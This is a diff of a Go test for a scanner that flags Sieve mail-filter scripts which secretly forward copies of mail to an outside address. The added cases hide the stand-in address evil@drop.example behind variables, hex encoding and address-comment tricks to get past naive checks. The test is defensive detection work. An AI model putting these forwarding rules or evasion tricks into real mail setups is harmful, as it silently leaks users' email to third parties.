@@ -13,17 +13,23 @@ func TestSieveVariableRedirectIsReported(t *testing.T) {
 	local := map[string]bool{"example.com": true}
 	const req = `require ["copy","variables","encoded-character"];` + "\n"
 	for name, script := range map[string]string{
-		"plain":           `redirect :copy "evil@drop.example";`,
-		"whole":           `set "d" "evil@drop.example"; redirect :copy "${d}";`,
-		"name case":       `set "D" "evil@drop.example"; redirect :copy "${d}";`,
-		"modifier":        `set :lower "d" "EVIL@DROP.EXAMPLE"; redirect :copy "${d}";`,
-		"match variable":  `if header :matches "X-To" "*" { redirect :copy "${1}"; }`,
-		"domain":          `set "d" "drop.example"; redirect :copy "evil@${d}";`,
-		"named domain":    `set "domain" "drop.example"; redirect :copy "evil@${domain}";`,
-		"local comment":   `set "x" "evil@drop.example"; redirect :copy "${x} (@example.com)";`,
-		"encoded sign":    `set "d" "evil@drop.example"; redirect :copy "${hex:24}{d}";`,
-		"text literal":    "set \"d\" \"evil@drop.example\"; redirect :copy text:\n${d}\n.\n;",
-		"later overwrite": `set "d" "evil@drop.example"; if false { set "d" "bob@example.com"; } redirect :copy "${d}";`,
+		"plain":                 `redirect :copy "evil@drop.example";`,
+		"whole":                 `set "d" "evil@drop.example"; redirect :copy "${d}";`,
+		"name case":             `set "D" "evil@drop.example"; redirect :copy "${d}";`,
+		"modifier":              `set :lower "d" "EVIL@DROP.EXAMPLE"; redirect :copy "${d}";`,
+		"match variable":        `if header :matches "X-To" "*" { redirect :copy "${1}"; }`,
+		"domain":                `set "d" "drop.example"; redirect :copy "evil@${d}";`,
+		"named domain":          `set "domain" "drop.example"; redirect :copy "evil@${domain}";`,
+		"local comment":         `set "x" "evil@drop.example"; redirect :copy "${x} (@example.com)";`,
+		"encoded sign":          `set "d" "evil@drop.example"; redirect :copy "${hex:24}{d}";`,
+		"text literal":          "set \"d\" \"evil@drop.example\"; redirect :copy text:\n${d}\n.\n;",
+		"comment ends early":    `set "x" ") evil@drop.example ("; redirect :copy "(${x})";`,
+		"comment then domain":   `set "x" ") evil@drop.example ("; redirect :copy "(${x}@example.com)";`,
+		"comment after name":    `set "x" ") <evil@drop.example> ("; redirect :copy "bob (${x}@example.com)";`,
+		"comment opened early":  `set "x" "evil@drop.example ("; set "y" "\\"; redirect :copy "${x}@example.com (${y}(c))";`,
+		"comment in the name":   `set "x" "\" <evil@drop.example> ("; set "y" "\\"; redirect :copy "\"${x}\" <bob@example.com> (${y}(c))";`,
+		"comment after address": `set "x" "a) <evil@drop.example> ("; redirect :copy "bob@example.com (${x})";`,
+		"later overwrite":       `set "d" "evil@drop.example"; if false { set "d" "bob@example.com"; } redirect :copy "${d}";`,
 	} {
 		t.Run(name, func(t *testing.T) {
 			for _, f := range scoreSieve(t, req+script, mb, local, []string{"bob@example.com: ${d}"}) {
@@ -37,6 +43,8 @@ func TestSieveVariableRedirectIsReported(t *testing.T) {
 	for name, script := range map[string]string{
 		"own domain":   `if envelope :matches "to" "*@*" { redirect :copy "${1}@example.com"; }`,
 		"named domain": `set "x" "bob"; redirect "Bob <${x}@example.com>";`,
+		"own name":     `set "n" "Bob"; redirect "\"${n}\" <bob@example.com>";`,
+		"own comment":  `redirect :copy "bob@example.com (Bob)";`,
 		"vacation":     `if header :matches "Subject" "*" { set "s" "${1}"; } vacation :subject "Re: ${s}" "Away. redirect \"${s}\";";`,
 		"folder":       `set "f" "Lists"; fileinto "${f}";`,
 	} {
